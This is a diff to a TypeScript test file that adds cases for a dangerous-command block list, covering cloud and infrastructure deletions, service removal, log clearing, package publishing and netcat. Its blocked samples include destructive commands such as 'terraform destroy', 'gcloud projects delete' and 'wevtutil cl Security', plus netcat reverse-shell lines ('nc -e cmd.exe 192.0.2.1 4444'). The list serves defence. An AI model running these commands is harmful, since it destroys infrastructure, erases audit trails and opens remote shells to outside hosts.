@@ -197,6 +197,67 @@ const CASES: RuleCase[] = [
     positive: ['fdisk /dev/sda', 'parted /dev/sdb', 'mkfs.ext4 /dev/sdb1', 'mkfs.fat -F32 /dev/sdb1', 'wipefs -a /dev/sdb', 'sudo fdisk /dev/sdc'],
     negative: ['fdisk -l', 'parted -l', 'mkfs --help', 'mkfs.fat --help', 'ls /dev/', 'df -h'],
   },
+  {
+    // 2026-12-05：云与 IaC（判据意图参照 cc-safety-net rulebooks；只读形态放行）。
+    ruleFragment: 'terraform\\s+destroy',
+    positive: ['terraform destroy'],
+    negative: ['terraform plan', 'terraform plan -destroy', 'terraform state list'],
+  },
+  {
+    ruleFragment: 'terraform\\s+apply',
+    positive: ['terraform apply -destroy -auto-approve'],
+    negative: ['terraform apply -auto-approve', 'terraform plan'],
+  },
+  {
+    ruleFragment: 'aws\\b[^|;&\\r\\n]*\\bs3\\s+(?:rb|rm)',
+    positive: ['aws s3 rb s3://bucket --force', 'aws s3 rm s3://bucket/key'],
+    negative: ['aws s3 ls', 'aws s3 cp a s3://b'],
+  },
+  {
+    ruleFragment: 'gcloud\\b[^|;&\\r\\n]*\\bprojects\\s+delete',
+    positive: ['gcloud projects delete p --quiet'],
+    negative: ['gcloud projects list', 'gcloud compute instances list'],
+  },
+  {
+    ruleFragment: 'az\\b[^|;&\\r\\n]*\\bgroup\\s+delete',
+    positive: ['az group delete -n rg --yes'],
+    negative: ['az group show -n rg', 'az vm list'],
+  },
+  {
+    ruleFragment: 'sc(?:\\.exe)?\\s+delete',
+    positive: ['sc delete MyService', 'sc.exe delete MyService', 'echo hi\nsc delete MyService'],
+    negative: ['sc query MyService', 'sc.exe query MyService'],
+  },
+  {
+    ruleFragment: 'systemctl\\s+(?:disable|mask)',
+    positive: ['systemctl disable nginx', 'systemctl mask nginx'],
+    negative: ['systemctl status nginx', 'systemctl list-units'],
+  },
+  {
+    ruleFragment: 'wevtutil(?:\\.exe)?\\s+cl',
+    positive: ['wevtutil cl Security'],
+    negative: ['wevtutil qe Security /c:1'],
+  },
+  {
+    ruleFragment: 'killall\\b',
+    positive: ['killall -9 node'],
+    negative: ['killall -0 node', 'killall node'],
+  },
+  {
+    ruleFragment: 'npm\\s+(?:publish|unpublish)',
+    positive: ['npm publish', 'npm unpublish my-pkg --force'],
+    negative: ['npm view react version', 'npm pack --dry-run', 'npm publish --dry-run'],
+  },
+  {
+    ruleFragment: 'cargo\\s+publish',
+    positive: ['cargo publish'],
+    negative: ['cargo build', 'cargo test', 'cargo publish --dry-run'],
+  },
+  {
+    ruleFragment: '(?:nc|ncat|netcat)',
+    positive: ['nc -e cmd.exe 192.0.2.1 4444', 'ncat -e /bin/sh host 4444'],
+    negative: ['nc -z host 443', 'nc -l 8080'],
+  },
 ];
 
 test('R3: 每条规则 positive 样例必须命中（防过窄漏拦）', () => {
